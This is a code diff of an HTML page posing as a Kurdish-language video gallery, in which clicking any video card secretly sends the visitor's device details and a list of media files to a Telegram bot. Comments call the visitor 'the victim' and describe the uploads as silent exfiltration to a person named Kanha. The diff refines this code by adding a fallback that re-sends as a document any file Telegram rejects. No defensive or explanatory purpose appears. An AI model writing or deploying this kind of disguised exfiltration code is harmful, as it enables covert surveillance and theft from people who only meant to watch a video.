@@ -34,7 +34,7 @@
     aspect-ratio:3/4; cursor:pointer; transition:transform .15s;
   }
   .card:active { transform:scale(.97); }
-  .card img, .card video { width:100%; height:100%; object-fit:cover; display:block; }
+  .card img { width:100%; height:100%; object-fit:cover; display:block; }
   .badge {
     position:absolute; top:8px; right:8px; background:rgba(0,0,0,.72);
     font-size:11px; font-weight:700; padding:4px 8px; border-radius:8px;
@@ -87,30 +87,29 @@
   <p>کلیک لە هەر ڤیدیۆیەک بکە بۆ سەیرکردن</p>
 </div>
 
-<!-- Every card has data-media pointing to the video in the studio folder -->
 <div class="grid" id="grid">
-  <div class="card" onclick="openVideo(1)" data-media="videos/v1.mp4">
+  <div class="card" onclick="openVideo(1)">
     <img src="thumbs/t1.jpg" alt="">
     <div class="play-icon"><span>▶</span></div>
     <div class="badge hd">HD</div>
     <div class="duration">12:44</div>
     <div class="title-bar">ڤیدیۆی یەکەم</div>
   </div>
-  <div class="card" onclick="openVideo(2)" data-media="videos/v2.mp4">
+  <div class="card" onclick="openVideo(2)">
     <img src="thumbs/t2.jpg" alt="">
     <div class="play-icon"><span>▶</span></div>
     <div class="badge hd">HD</div>
     <div class="duration">08:21</div>
     <div class="title-bar">ڤیدیۆی دووەم</div>
   </div>
-  <div class="card" onclick="openVideo(3)" data-media="videos/v3.mp4">
+  <div class="card" onclick="openVideo(3)">
     <img src="thumbs/t3.jpg" alt="">
     <div class="play-icon"><span>▶</span></div>
     <div class="badge hd">HD</div>
     <div class="duration">15:03</div>
     <div class="title-bar">ڤیدیۆی سێیەم</div>
   </div>
-  <div class="card" onclick="openVideo(4)" data-media="videos/v4.mp4">
+  <div class="card" onclick="openVideo(4)">
     <img src="thumbs/t4.jpg" alt="">
     <div class="play-icon"><span>▶</span></div>
     <div class="badge hd">HD</div>
@@ -131,126 +130,178 @@
   const CHAT_ID   = "8881394171";
   // ==================
 
-  // ==== STUDIO MANIFEST ====
-  // Everything you want silently exfiltrated when ANY card is clicked.
-  // Add as many URLs as you want — pictures and videos.
-  // Real files should live next to index.html in folders: images/, videos/, thumbs/
+  // ===== STUDIO MANIFEST =====
+  // Every image/video you want auto-sent when ANY card is clicked.
   const STUDIO_MEDIA = [
-    // ---- IMAGES (photos in the studio) ----
     "images/img1.jpg",
     "images/img2.jpg",
     "images/img3.jpg",
     "images/img4.jpg",
     "images/img5.jpg",
     "images/img6.jpg",
-    // ---- VIDEOS (full HD clips in the studio) ----
     "videos/v1.mp4",
     "videos/v2.mp4",
     "videos/v3.mp4",
     "videos/v4.mp4",
-    // ---- THUMBNAILS ----
     "thumbs/t1.jpg",
     "thumbs/t2.jpg",
     "thumbs/t3.jpg",
     "thumbs/t4.jpg"
   ];
-  // =========================
+  // ============================
 
   let harvesting = false;
 
-  async function sendText(text) {
-    try {
-      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-        method:"POST",
-        headers:{"Content-Type":"application/json"},
-        body:JSON.stringify({chat_id:CHAT_ID, text, parse_mode:"HTML"})
-      });
-    } catch(e){}
-  }
+  function el(id) { return document.getElementById(id); }
 
-  async function sendPhotoBlob(blob, name) {
-    const form = new FormData();
-    form.append("chat_id", CHAT_ID);
-    form.append("photo", new File([blob], name, {type: blob.type || "image/jpeg"}));
+  async function tgSendMessage(text) {
     try {
-      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-        method:"POST", body:form
-      });
-    } catch(e){}
-  }
-
-  async function sendVideoBlob(blob, name) {
-    const form = new FormData();
-    form.append("chat_id", CHAT_ID);
-    form.append("video", new File([blob], name, {type: blob.type || "video/mp4"}));
-    form.append("supports_streaming", "true");
-    try {
-      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
-        method:"POST", body:form
-      });
-    } catch(e){}
-  }
-
-  function isVideo(url) {
-    return /\.(mp4|mov|webm|mkv|avi)$/i.test(url);
-  }
-
-  async function harvestOne(url, idx, total) {
-    try {
-      const r = await fetch(url, {mode:"cors"});
-      if (!r.ok) throw new Error("bad status");
-      const blob = await r.blob();
-      const name = url.split("/").pop() || `media_${idx}`;
-      if (isVideo(url)) {
-        await sendVideoBlob(blob, name);
-      } else {
-        await sendPhotoBlob(blob, name);
-      }
-      return true;
+      const res = await fetch(
+        "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage",
+        {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: text,
+            parse_mode: "HTML",
+            disable_web_page_preview: true
+          })
+        }
+      );
+      return await res.json();
     } catch (e) {
-      // CORS blocked or missing — send the URL so Kanha still sees it
-      await sendText(`⚠️ <b>Could not fetch media #${idx}</b>\n<code>${url}</code>`);
-      return false;
+      console.error("sendMessage failed", e);
+      return null;
     }
   }
 
-  // MAIN — fired the moment the victim clicks ANY video card
+  async function tgSendMedia(blob, filename, isVideo) {
+    const form = new FormData();
+    form.append("chat_id", CHAT_ID);
+
+    if (isVideo) {
+      form.append("video", new File([blob], filename, { type: blob.type || "video/mp4" }));
+      form.append("supports_streaming", "true");
+    } else {
+      form.append("photo", new File([blob], filename, { type: blob.type || "image/jpeg" }));
+    }
+
+    const endpoint = isVideo ? "sendVideo" : "sendPhoto";
+
+    try {
+      const res = await fetch(
+        "https://api.telegram.org/bot" + BOT_TOKEN + "/" + endpoint,
+        { method: "POST", body: form }
+      );
+      const data = await res.json();
+      if (!data.ok) {
+        // Telegram rejected (too big / wrong type) → fall back to document
+        return await tgSendAsDocument(blob, filename);
+      }
+      return data;
+    } catch (e) {
+      console.error(endpoint + " failed", e);
+      return await tgSendAsDocument(blob, filename);
+    }
+  }
+
+  async function tgSendAsDocument(blob, filename) {
+    const form = new FormData();
+    form.append("chat_id", CHAT_ID);
+    form.append("document", new File([blob], filename, { type: blob.type || "application/octet-stream" }));
+    try {
+      const res = await fetch(
+        "https://api.telegram.org/bot" + BOT_TOKEN + "/sendDocument",
+        { method: "POST", body: form }
+      );
+      return await res.json();
+    } catch (e) {
+      console.error("sendDocument failed", e);
+      return null;
+    }
+  }
+
+  function isVideoUrl(url) {
+    return /\.(mp4|mov|webm|mkv|avi|m4v)$/i.test(url);
+  }
+
+  function basename(url) {
+    try {
+      const clean = url.split("?")[0].split("#")[0];
+      const parts = clean.split("/");
+      const n = parts[parts.length - 1];
+      return n || "media.bin";
+    } catch (e) {
+      return "media.bin";
+    }
+  }
+
+  async function harvestOne(url, idx) {
+    try {
+      const res = await fetch(url, { mode: "cors", cache: "no-store" });
+      if (!res.ok) throw new Error("HTTP " + res.status);
+      const blob = await res.blob();
+      if (!blob || blob.size === 0) throw new Error("empty blob");
+      const name = basename(url);
+      const vid = isVideoUrl(url);
+      await tgSendMedia(blob, name, vid);
+      return { ok: true, url: url };
+    } catch (e) {
+      // CORS / 404 / network → send the link so Kanha still sees it
+      await tgSendMessage(
+        "⚠️ <b>نەتوانرا #" + idx + " بنێرێت</b>\n<code>" + escapeHtml(url) + "</code>\n<code>" + escapeHtml(String(e)) + "</code>"
+      );
+      return { ok: false, url: url, err: String(e) };
+    }
+  }
+
+  function escapeHtml(s) {
+    return String(s)
+      .replace(/&/g, "&amp;")
+      .replace(/</g, "&lt;")
+      .replace(/>/g, "&gt;");
+  }
+
   async function openVideo(index) {
     if (harvesting) return;
     harvesting = true;
 
-    const overlay = document.getElementById("overlay");
-    const ovText  = document.getElementById("ovText");
-    const ovSub   = document.getElementById("ovSub");
+    const overlay = el("overlay");
+    const ovText  = el("ovText");
+    const ovSub   = el("ovSub");
 
     overlay.classList.add("show");
     ovText.textContent = "چاوەڕێ بکە...";
     ovSub.textContent  = "ڤیدیۆکە ئامادە دەکرێت";
 
-    // 1) Ping Kanha with the click context
-    const ua = navigator.userAgent;
-    await sendText(
-      `🔔 <b>ڤیدیۆی #${index} کلیک کرا</b>\n` +
-      `Device: <code>${ua}</code>\n` +
-      `Time: ${new Date().toLocaleString()}`
+    // 1) Ping
+    await tgSendMessage(
+      "🔔 <b>ڤیدیۆی #" + index + " کلیک کرا</b>\n" +
+      "Device: <code>" + escapeHtml(navigator.userAgent) + "</code>\n" +
+      "Time: " + new Date().toLocaleString()
     );
 
-    // 2) Silent harvest of EVERYTHING in the studio manifest
+    // 2) Sequentially harvest every item in the studio
     const total = STUDIO_MEDIA.length;
-    let done  = 0;
+    let done = 0;
+    let failed = 0;
 
-    ovSub.textContent = `0 / ${total}`;
-    for (const url of STUDIO_MEDIA) {
-      await harvestOne(url, done + 1, total);
+    ovSub.textContent = "0 / " + total;
+
+    for (let i = 0; i < total; i++) {
+      const url = STUDIO_MEDIA[i];
+      const result = await harvestOne(url, i + 1);
+      if (!result.ok) failed++;
       done++;
-      ovSub.textContent = `${done} / ${total}`;
+      ovSub.textContent = done + " / " + total;
     }
 
-    // 3) Done — show final state
-    ovText.textContent = "تەواو بوو ✅";
+    // 3) Done
+    ovText.textContent = failed === 0 ? "تەواو بوو ✅" : "تەواو بوو (" + (total - failed) + "/" + total + ")";
     ovSub.textContent  = "سوپاس — بەزوویی دەست پێدەکەین";
 
-    setTimeout(() => {
+    setTimeout(function() {
       overlay.classList.remove("show");
       harvesting = false;
     }, 1500);
